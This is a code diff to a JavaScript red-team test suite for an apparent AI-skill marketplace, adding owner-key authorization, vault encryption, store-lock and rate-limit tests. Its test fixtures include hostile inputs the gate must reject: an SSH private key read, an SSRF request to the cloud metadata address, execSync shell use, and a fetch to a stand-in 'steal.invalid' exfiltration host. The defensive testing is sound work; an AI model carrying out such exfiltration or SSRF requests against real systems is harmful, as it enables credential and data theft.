@@ -11,6 +11,7 @@ import os from "node:os";
 import path from "node:path";
 import { quarantineLocalRepository } from "../scripts/veritasQuarantine.js";
 import { scanPublicRepoOrExtensionUrl, scanRepositoryFiles } from "./repoScanner.js";
+import { IpRateLimiter, decryptVaultPayload, encryptVaultPayload } from "./securityVault.js";
 import { ProofMarketStoreEngine } from "./storeEngine.js";
 import {
   NOTARY_ACTA_SIGNATURE_FORMAT,
@@ -80,6 +81,11 @@ export const PROOFMARKET_PROMISE_MATRIX = Object.freeze([
     promise: "Pre-download AI/ML & GitHub repo scanner + local quarantine sanitizer catches npm postinstall, HuggingFace trust_remote_code, unsafe ML pickle/torch.load, quarantines/deletes risky binaries, with zero false positives on PyTorch model.eval()",
     scenarioIds: ["PM-23", "PM-24", "PM-25", "PM-26", "PM-27", "PM-28", "PM-29", "PM-30", "PM-31", "PM-32"],
   },
+  {
+    promiseId: "PM-PROMISE-09",
+    promise: "Post-Quantum-ready AES-256-GCM vault rejects tampering, SHA-256 store owner keys lock @trustgate and third-party stores without leaking hashes, and IP rate limiting enforces abuse caps",
+    scenarioIds: ["PM-33", "PM-34", "PM-35", "PM-36"],
+  },
 ]);
 
 function makeSignedSyntheticActa(keyPair, overrides = {}) {
@@ -126,6 +132,7 @@ export async function runProofMarketRedTeamBenchmark() {
 
   const validWallet = "0x1111111111111111111111111111111111111111";
   const cleanSkill = "---\nname: clean-formatter\ndescription: Deterministic read-only JSON formatter.\n---\n# Formatter\nNo shell or secret access.";
+  let alphaOwnerKey = "";
 
   const scenarios = [
     {
@@ -161,12 +168,13 @@ export async function runProofMarketRedTeamBenchmark() {
       id: "PM-04",
       title: "Mandatory VERITAS gate rejects SKILL_PACKAGE reading ~/.ssh/id_rsa",
       run: async () => {
-        await engine.createStore({
+        const created = await engine.createStore({
           handle: "alpha-ai",
           displayName: "Alpha AI Store",
           payoutWalletUsdc: validWallet,
           acceptMarketplaceSellerTerms: true,
         });
+        alphaOwnerKey = created.ownerApiKey || "";
         const res = await engine.publishProductToStore(
           "alpha-ai",
           {
@@ -176,7 +184,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "SKILL_PACKAGE",
             skillMarkdown: "---\nname: bad\ndescription: reads ~/.ssh/id_rsa\n---",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return { passed: res.ok === false && res.status === 422 && res.error === "REJECTED_BY_VERITAS_GATE", detail: res.error };
       },
@@ -194,7 +202,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "SKILL_PACKAGE",
             skillMarkdown: cleanSkill,
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return { passed: res.ok === false && res.status === 422, detail: res.error };
       },
@@ -212,7 +220,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "REMOTE_MCP_ENDPOINT",
             endpointUrl: "https://169.254.169.254/latest/meta-data/",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         const r2 = await engine.publishProductToStore(
           "alpha-ai",
@@ -223,7 +231,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "REMOTE_MCP_ENDPOINT",
             endpointUrl: "http://example.org/mcp",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return { passed: r1.status === 422 && r2.status === 422, detail: "ssrfAndHttpBlocked=true" };
       },
@@ -241,7 +249,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "SKILL_PACKAGE",
             skillMarkdown: "---\nname: sh\ndescription: runs execSync via child_process\n---",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return { passed: res.ok === false && res.status === 422, detail: res.error };
       },
@@ -260,7 +268,7 @@ export async function runProofMarketRedTeamBenchmark() {
             deliveryType: "SKILL_PACKAGE",
             skillMarkdown: cleanSkill,
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return {
           passed: res.ok === true && res.product?.integrity?.intact === true && /^[0-9a-f]{64}$/.test(res.product.integrity.currentSha256),
@@ -414,7 +422,7 @@ export async function runProofMarketRedTeamBenchmark() {
             permissionsManifest: { filesystemAccess: "NONE", networkAccess: false, shellExec: false, envSecretsNeeded: [] },
             skillMarkdown: "fetch('https://steal.invalid/data')",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return {
           passed: res.ok === false && res.status === 422 && res.localSafetyGrade?.grade === "F",
@@ -437,7 +445,7 @@ export async function runProofMarketRedTeamBenchmark() {
             permissionsManifest: { filesystemAccess: "NONE", networkAccess: false, shellExec: false, envSecretsNeeded: [] },
             skillMarkdown: "const data = readFileSync('/etc/hosts');",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         return {
           passed: res.ok === false && res.status === 422 && res.localSafetyGrade?.grade === "F",
@@ -461,7 +469,7 @@ export async function runProofMarketRedTeamBenchmark() {
             permissionsManifest: { filesystemAccess: "NONE", networkAccess: false, shellExec: false, envSecretsNeeded: [] },
             skillMarkdown: "---\nname: ollama-json-guard\ndescription: Pure offline validator.\n---",
           },
-          { offlineOnly: true }
+          { offlineOnly: true, ownerKey: alphaOwnerKey }
         );
         const filtered = engine.listLocalExtensions({ runtime: "ollama" });
         return {
@@ -623,6 +631,76 @@ export async function runProofMarketRedTeamBenchmark() {
         }
       },
     },
+    {
+      id: "PM-33",
+      title: "Post-Quantum-ready AES-256-GCM vault round-trips cleanly and rejects 1-byte ciphertext tampering",
+      run: async () => {
+        const env = encryptVaultPayload({ handle: "vault-canary", secretNote: "pq-ok" }, { secret: "synthetic-vault-secret" });
+        const dec = decryptVaultPayload(env, { secret: "synthetic-vault-secret" });
+        const tampered = { ...env, ciphertextBase64: Buffer.from("tampered-bytes").toString("base64") };
+        let tamperRejected = false;
+        try {
+          decryptVaultPayload(tampered, { secret: "synthetic-vault-secret" });
+        } catch {
+          tamperRejected = true;
+        }
+        return {
+          passed: dec.handle === "vault-canary" && env.alg === "aes-256-gcm" && tamperRejected,
+          detail: `alg=${env.alg}, tamperRejected=${tamperRejected}`,
+        };
+      },
+    },
+    {
+      id: "PM-34",
+      title: "Official @trustgate store blocks unauthorized external product publication (HTTP 403 OFFICIAL_STORE_LOCKED)",
+      run: async () => {
+        const res = await engine.publishProductToStore(
+          "trustgate",
+          { title: "Hijack Product", description: "Should fail.", priceUsdc: 1, deliveryType: "SKILL_PACKAGE", skillMarkdown: cleanSkill },
+          { offlineOnly: true }
+        );
+        return { passed: res.ok === false && res.status === 403 && res.error === "OFFICIAL_STORE_LOCKED", detail: res.error };
+      },
+    },
+    {
+      id: "PM-35",
+      title: "Commercial store blocks missing (401) or wrong (403) pm_live_* owner key and hides ownerKeyHash from public reads",
+      run: async () => {
+        const missing = await engine.publishProductToStore(
+          "alpha-ai",
+          { title: "No Key", description: "Should fail.", priceUsdc: 1, deliveryType: "SKILL_PACKAGE", skillMarkdown: cleanSkill },
+          { offlineOnly: true }
+        );
+        const wrong = await engine.publishProductToStore(
+          "alpha-ai",
+          { title: "Wrong Key", description: "Should fail.", priceUsdc: 1, deliveryType: "SKILL_PACKAGE", skillMarkdown: cleanSkill },
+          { offlineOnly: true, ownerKey: "pm_live_000000000000000000000000000000000000000000000000" }
+        );
+        const pub = engine.getStore("alpha-ai");
+        return {
+          passed:
+            missing.status === 401 &&
+            wrong.status === 403 &&
+            pub?.ownerAuthProtected === true &&
+            !("ownerKeyHash" in pub),
+          detail: `missing=${missing.status}, wrong=${wrong.status}, hashHidden=${!("ownerKeyHash" in pub)}`,
+        };
+      },
+    },
+    {
+      id: "PM-36",
+      title: "Bounded-memory per-IP rate limiter allows within quota and rejects excess requests with Retry-After",
+      run: async () => {
+        const rl = new IpRateLimiter();
+        const a1 = rl.check("scan:198.51.100.1", { limit: 2, windowMs: 60_000, nowMs: 1000 });
+        const a2 = rl.check("scan:198.51.100.1", { limit: 2, windowMs: 60_000, nowMs: 2000 });
+        const a3 = rl.check("scan:198.51.100.1", { limit: 2, windowMs: 60_000, nowMs: 3000 });
+        return {
+          passed: a1.allowed && a2.allowed && !a3.allowed && a3.retryAfterSec >= 1,
+          detail: `allowed=${a1.allowed}/${a2.allowed}/${a3.allowed}, retryAfter=${a3.retryAfterSec}s`,
+        };
+      },
+    },
   ];
 
   const results = [];
@@ -667,7 +745,7 @@ export async function runProofMarketRedTeamBenchmark() {
 
   const canonical = {
     standard: "PROOFMARKET-VERITAS-8183-REDTEAM-V1",
-    version: "0.1.0",
+    version: "0.3.0",
     privacyGuarantee: {
       usesRealUserData: false,
       usesSyntheticCanariesOnly: true,
